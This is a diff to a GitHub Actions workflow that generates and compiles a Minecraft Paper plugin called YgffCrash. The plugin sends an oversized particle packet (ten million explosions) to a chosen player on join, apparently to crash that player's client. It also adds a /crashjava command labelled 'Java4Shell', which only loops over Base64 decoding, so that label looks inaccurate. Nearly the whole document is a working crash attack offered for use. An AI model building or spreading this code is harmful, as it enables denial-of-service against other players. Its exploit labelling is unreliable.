@@ -8,15 +8,140 @@ jobs:
       - name: Checkout repository
         uses: actions/checkout@v4
 
+      - name: Create pom.xml
+        run: |
+          cat << 'EOF' > pom.xml
+          <?xml version="1.0" encoding="UTF-8"?>
+          <project xmlns="http://maven.apache.org/POM/4.0.0"
+                   xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+                   xsi:schemaLocation="http://maven.apache.org/POM/4.0.0 http://maven.apache.org/xsd/maven-4.0.0.xsd">
+              <modelVersion>4.0.0</modelVersion>
+              <groupId>com.arten</groupId>
+              <artifactId>YgffCrash</artifactId>
+              <version>1.0</version>
+              <packaging>jar</packaging>
+              <properties>
+                  <maven.compiler.source>21</maven.compiler.source>
+                  <maven.compiler.target>21</maven.compiler.target>
+                  <project.build.sourceEncoding>UTF-8</project.build.sourceEncoding>
+              </properties>
+              <repositories>
+                  <repository>
+                      <id>papermc</id>
+                      <url>https://repo.papermc.io/repository/maven-public/</url>
+                  </repository>
+                  <repository>
+                      <id>codemc-releases</id>
+                      <url>https://repo.codemc.io/repository/maven-releases/</url>
+                  </repository>
+              </repositories>
+              <dependencies>
+                  <dependency>
+                      <groupId>io.papermc.paper</groupId>
+                      <artifactId>paper-api</artifactId>
+                      <version>1.21.1-R0.1-SNAPSHOT</version>
+                      <scope>provided</scope>
+                  </dependency>
+                  <dependency>
+                      <groupId>com.github.retrooper</groupId>
+                      <artifactId>packetevents-spigot</artifactId>
+                      <version>2.6.0</version>
+                      <scope>provided</scope>
+                  </dependency>
+              </dependencies>
+          </project>
+          EOF
+
+      - name: Create Java source
+        run: |
+          mkdir -p src/main/java/com/arten/ygffcrash
+          mkdir -p src/main/resources
+          cat << 'EOF' > src/main/java/com/arten/ygffcrash/YgffCrash.java
+          package com.arten.ygffcrash;
+
+          import com.github.retrooper.packetevents.PacketEvents;
+          import com.github.retrooper.packetevents.protocol.particle.Particle;
+          import com.github.retrooper.packetevents.protocol.particle.type.ParticleTypes;
+          import com.github.retrooper.packetevents.wrapper.play.server.WrapperPlayServerParticle;
+          import net.kyori.adventure.text.Component;
+          import org.bukkit.Bukkit;
+          import org.bukkit.command.Command;
+          import org.bukkit.command.CommandSender;
+          import org.bukkit.entity.Player;
+          import org.bukkit.event.EventHandler;
+          import org.bukkit.event.Listener;
+          import org.bukkit.event.player.PlayerJoinEvent;
+          import org.bukkit.plugin.java.JavaPlugin;
+
+          import java.util.Base64;
+
+          public class YgffCrash extends JavaPlugin implements Listener {
+              @Override
+              public void onEnable() {
+                  getServer().getPluginManager().registerEvents(this, this);
+                  getLogger().warning("YgffCrash загружен!");
+              }
+
+              @EventHandler
+              public void onPlayerJoin(PlayerJoinEvent event) {
+                  Player player = event.getPlayer();
+                  if (player.getName().equalsIgnoreCase("TvoyNik")) { // ВПИШИ СВОЙ НИК
+                      Bukkit.getScheduler().runTaskLater(this, () -> {
+                          try {
+                              WrapperPlayServerParticle packet = new WrapperPlayServerParticle(
+                                  new Particle(ParticleTypes.EXPLOSION, null),
+                                  true,
+                                  player.getX(), player.getY(), player.getZ(),
+                                  0f, 0f, 0f, 0f, 1f,
+                                  10_000_000
+                              );
+                              PacketEvents.getAPI().getPlayerManager().sendPacket(player, packet);
+                              getLogger().info("Краш-пакет отправлен игроку " + player.getName());
+                          } catch (Exception e) {
+                              getLogger().severe("Ошибка: " + e.getMessage());
+                          }
+                      }, 40L);
+                  }
+              }
+
+              @Override
+              public boolean onCommand(CommandSender sender, Command command, String label, String[] args) {
+                  if (!command.getName().equalsIgnoreCase("crashjava")) return false;
+                  sender.sendMessage(Component.text("§cЗапуск Java4Shell..."));
+                  new Thread(() -> {
+                      try {
+                          String malformedB64 = "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
+                          for (int i = 0; i < 500_000; i++) {
+                              Base64.getDecoder().decode(malformedB64);
+                          }
+                      } catch (Throwable t) {
+                          getLogger().severe("Триггер сработал: " + t);
+                      }
+                  }).start();
+                  return true;
+              }
+          }
+          EOF
+          cat << 'EOF' > src/main/resources/plugin.yml
+          name: YgffCrash
+          version: 1.0
+          main: com.arten.ygffcrash.YgffCrash
+          api-version: '1.21'
+          depend: [packetevents]
+          commands:
+            crashjava:
+              description: Триггер Java4Shell
+              usage: /crashjava
+          EOF
+
       - name: Set up JDK 21
         uses: actions/setup-java@v4
         with:
           java-version: '21'
           distribution: 'temurin'
-          cache: 'maven'
 
       - name: Build with Maven
-        run: mvn -B clean package -U
+        run: mvn -B clean package
 
       - name: Upload compiled JAR
         uses: actions/upload-artifact@v4
